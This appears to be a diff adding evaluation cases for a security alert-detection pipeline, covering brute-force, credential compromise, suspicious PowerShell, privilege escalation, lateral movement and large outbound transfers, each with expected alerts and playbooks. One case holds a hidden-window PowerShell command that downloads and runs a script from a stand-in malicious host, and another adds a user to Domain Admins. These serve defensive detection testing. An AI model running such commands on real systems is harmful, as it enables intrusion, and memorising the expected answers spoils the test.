@@ -1,0 +1,164 @@
+{
+  "case_id": "eval_bf_standard",
+  "description": "Five failed logins from one external IP against one account within 10 minutes. Expect BRUTE_FORCE only, one incident, brute_force playbook retrieved.",
+  "events": [
+    {"event_id": "bf1", "timestamp": "2026-10-01T02:00:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf2", "timestamp": "2026-10-01T02:00:45", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf3", "timestamp": "2026-10-01T02:01:30", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf4", "timestamp": "2026-10-01T02:02:15", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf5", "timestamp": "2026-10-01T02:03:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"}
+  ],
+  "expected_alerts": ["BRUTE_FORCE"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["brute_force"],
+  "expected_recommendation_actions": ["Block or rate-limit source IP at the perimeter"]
+}
+{
+  "case_id": "eval_bf_out_of_order",
+  "description": "Same five brute-force failures but ingested out of order. Symmetric time window must still fire BRUTE_FORCE exactly once.",
+  "events": [
+    {"event_id": "bf_o1", "timestamp": "2026-10-01T02:03:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_o2", "timestamp": "2026-10-01T02:00:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_o3", "timestamp": "2026-10-01T02:02:15", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_o4", "timestamp": "2026-10-01T02:01:30", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_o5", "timestamp": "2026-10-01T02:00:45", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"}
+  ],
+  "expected_alerts": ["BRUTE_FORCE"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["brute_force"],
+  "expected_recommendation_actions": ["Block or rate-limit source IP at the perimeter"]
+}
+{
+  "case_id": "eval_bf_below_threshold",
+  "description": "Four failed logins from one IP - below the threshold of 5. Expect zero alerts.",
+  "events": [
+    {"event_id": "bf_t1", "timestamp": "2026-10-01T02:00:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_t2", "timestamp": "2026-10-01T02:00:45", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_t3", "timestamp": "2026-10-01T02:01:30", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "bf_t4", "timestamp": "2026-10-01T02:02:15", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"}
+  ],
+  "expected_alerts": [],
+  "expected_incident_count": 0,
+  "expected_playbook_doc_ids": [],
+  "expected_recommendation_actions": []
+}
+{
+  "case_id": "eval_cc_standard",
+  "description": "Four failed logins followed by a successful login from the same source IP within 10 minutes. Expect POSSIBLE_CREDENTIAL_COMPROMISE, one incident, credential_compromise playbook retrieved.",
+  "events": [
+    {"event_id": "cc_f1", "timestamp": "2026-10-01T03:11:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_f2", "timestamp": "2026-10-01T03:11:40", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_f3", "timestamp": "2026-10-01T03:12:20", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_f4", "timestamp": "2026-10-01T03:13:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_s1", "timestamp": "2026-10-01T03:14:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Successful authentication for admin01"}
+  ],
+  "expected_alerts": ["POSSIBLE_CREDENTIAL_COMPROMISE"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["credential_compromise"],
+  "expected_recommendation_actions": ["Temporarily disable the affected account pending verification"]
+}
+{
+  "case_id": "eval_cc_success_first",
+  "description": "Successful login first, then three failures within the same 10-minute window. The credential-compromise rule centers on the success and looks both directions, so it must still fire.",
+  "events": [
+    {"event_id": "cc_sf_s", "timestamp": "2026-10-01T03:14:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Successful authentication for admin01"},
+    {"event_id": "cc_sf_f1", "timestamp": "2026-10-01T03:11:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_sf_f2", "timestamp": "2026-10-01T03:11:40", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"},
+    {"event_id": "cc_sf_f3", "timestamp": "2026-10-01T03:12:20", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "185.220.101.45", "username": "admin01", "hostname": "WS-104", "message": "Failed authentication for admin01"}
+  ],
+  "expected_alerts": ["POSSIBLE_CREDENTIAL_COMPROMISE"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["credential_compromise"],
+  "expected_recommendation_actions": ["Temporarily disable the affected account pending verification"]
+}
+{
+  "case_id": "eval_ps_single",
+  "description": "One suspicious PowerShell execution with encoded command and obfuscation flags. Expect SUSPICIOUS_POWERSHELL, one incident, suspicious_powershell playbook retrieved.",
+  "events": [
+    {"event_id": "ps1", "timestamp": "2026-10-02T14:05:00", "source": "endpoint", "event_type": "process_create", "severity": "medium", "username": "dcole", "hostname": "WS-310", "process": "powershell.exe", "command": "powershell -nop -windowstyle hidden IEX (New-Object Net.WebClient).DownloadString('http://malicious.example/payload.ps1')", "message": "PowerShell process created"}
+  ],
+  "expected_alerts": ["SUSPICIOUS_POWERSHELL"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["suspicious_powershell"],
+  "expected_recommendation_actions": ["Terminate the suspicious process if still running"]
+}
+{
+  "case_id": "eval_pe_single",
+  "description": "Standard account added to Domain Admins group with no prior failures. Expect PRIVILEGE_ESCALATION, one incident, privilege_escalation playbook retrieved.",
+  "events": [
+    {"event_id": "pe1", "timestamp": "2026-10-02T16:42:00", "source": "identity", "event_type": "group_membership_change", "severity": "high", "username": "tnguyen", "hostname": "WS-451", "message": "tnguyen added to Domain Admins group", "command": "net group \"Domain Admins\" tnguyen /add /domain"}
+  ],
+  "expected_alerts": ["PRIVILEGE_ESCALATION"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["privilege_escalation"],
+  "expected_recommendation_actions": ["Review and, if unauthorized, revert the privileged group membership change"]
+}
+{
+  "case_id": "eval_lm_4hosts",
+  "description": "One account authenticates to four distinct hosts within six minutes. Expect POSSIBLE_LATERAL_MOVEMENT, one incident, lateral_movement playbook retrieved.",
+  "events": [
+    {"event_id": "lm1", "timestamp": "2026-10-02T20:00:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "FILESRV-01", "message": "Successful authentication for svc_backup"},
+    {"event_id": "lm2", "timestamp": "2026-10-02T20:02:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "FILESRV-02", "message": "Successful authentication for svc_backup"},
+    {"event_id": "lm3", "timestamp": "2026-10-02T20:04:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "DB-07", "message": "Successful authentication for svc_backup"},
+    {"event_id": "lm4", "timestamp": "2026-10-02T20:06:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "DC-01", "message": "Successful authentication for svc_backup"}
+  ],
+  "expected_alerts": ["POSSIBLE_LATERAL_MOVEMENT"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["lateral_movement"],
+  "expected_recommendation_actions": ["Review authentication logs across all accessed hosts for the affected account"]
+}
+{
+  "case_id": "eval_lm_below_threshold",
+  "description": "One account authenticates to only three distinct hosts - below the lateral-movement threshold of four. Expect zero alerts.",
+  "events": [
+    {"event_id": "lm_t1", "timestamp": "2026-10-02T20:00:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "FILESRV-01", "message": "Successful authentication for svc_backup"},
+    {"event_id": "lm_t2", "timestamp": "2026-10-02T20:02:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "FILESRV-02", "message": "Successful authentication for svc_backup"},
+    {"event_id": "lm_t3", "timestamp": "2026-10-02T20:04:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.1.15", "username": "svc_backup", "hostname": "DB-07", "message": "Successful authentication for svc_backup"}
+  ],
+  "expected_alerts": [],
+  "expected_incident_count": 0,
+  "expected_playbook_doc_ids": [],
+  "expected_recommendation_actions": []
+}
+{
+  "case_id": "eval_ec_large_transfer",
+  "description": "One outbound connection to an external IP with a large byte transfer. Expect SUSPICIOUS_EXTERNAL_CONNECTION, one incident, external_connection playbook retrieved.",
+  "events": [
+    {"event_id": "ec1", "timestamp": "2026-10-01T03:18:00", "source": "network", "event_type": "network_connection", "severity": "medium", "source_ip": "10.0.5.20", "destination_ip": "91.219.237.14", "username": "admin01", "hostname": "WS-104", "bytes_transferred": 184000000, "message": "Large outbound transfer from WS-104 to 91.219.237.14"}
+  ],
+  "expected_alerts": ["SUSPICIOUS_EXTERNAL_CONNECTION"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["external_connection"],
+  "expected_recommendation_actions": ["Block the destination IP/domain at the firewall"]
+}
+{
+  "case_id": "eval_benign_admin",
+  "description": "Routine admin work: clean logins, ordinary PowerShell cmdlets, service restart across two hosts. Expect zero alerts and zero incidents (false-positive check).",
+  "events": [
+    {"event_id": "ba1", "timestamp": "2026-10-02T09:00:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.2.5", "username": "sysadmin", "hostname": "WS-050", "message": "Successful authentication for sysadmin"},
+    {"event_id": "ba2", "timestamp": "2026-10-02T09:01:00", "source": "endpoint", "event_type": "process_create", "severity": "informational", "username": "sysadmin", "hostname": "WS-050", "process": "powershell.exe", "command": "Get-ADUser -Filter * | Select-Object Name,Enabled", "message": "Routine PowerShell AD query"},
+    {"event_id": "ba3", "timestamp": "2026-10-02T09:05:00", "source": "endpoint", "event_type": "process_create", "severity": "informational", "username": "sysadmin", "hostname": "WS-050", "process": "powershell.exe", "command": "Restart-Service -Name Spooler", "message": "Routine service restart"},
+    {"event_id": "ba4", "timestamp": "2026-10-02T09:10:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.2.5", "username": "sysadmin", "hostname": "PRINTSRV-01", "message": "Successful authentication for sysadmin"}
+  ],
+  "expected_alerts": [],
+  "expected_incident_count": 0,
+  "expected_playbook_doc_ids": [],
+  "expected_recommendation_actions": []
+}
+{
+  "case_id": "eval_mixed_benign_malicious",
+  "description": "A brute-force burst mixed with benign admin events. The benign events must not join the malicious incident. Expect BRUTE_FORCE alert, one incident, benign event IDs excluded from incident evidence.",
+  "events": [
+    {"event_id": "mix_f1", "timestamp": "2026-10-01T02:00:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "mix_f2", "timestamp": "2026-10-01T02:00:45", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "mix_f3", "timestamp": "2026-10-01T02:01:30", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "mix_f4", "timestamp": "2026-10-01T02:02:15", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "mix_f5", "timestamp": "2026-10-01T02:03:00", "source": "authentication", "event_type": "login_failure", "severity": "low", "source_ip": "203.0.113.7", "username": "jsmith", "hostname": "WS-220", "message": "Failed authentication for jsmith"},
+    {"event_id": "mix_ok1", "timestamp": "2026-10-01T02:05:00", "source": "authentication", "event_type": "login_success", "severity": "informational", "source_ip": "10.0.0.9", "username": "sysadmin", "hostname": "PRINT-1", "message": "Successful authentication for sysadmin"},
+    {"event_id": "mix_ok2", "timestamp": "2026-10-01T02:06:00", "source": "endpoint", "event_type": "process_create", "severity": "informational", "username": "sysadmin", "hostname": "PRINT-1", "process": "powershell.exe", "command": "Get-Service", "message": "Routine service query"}
+  ],
+  "expected_alerts": ["BRUTE_FORCE"],
+  "expected_incident_count": 1,
+  "expected_playbook_doc_ids": ["brute_force"],
+  "expected_recommendation_actions": ["Block or rate-limit source IP at the perimeter"]
+}
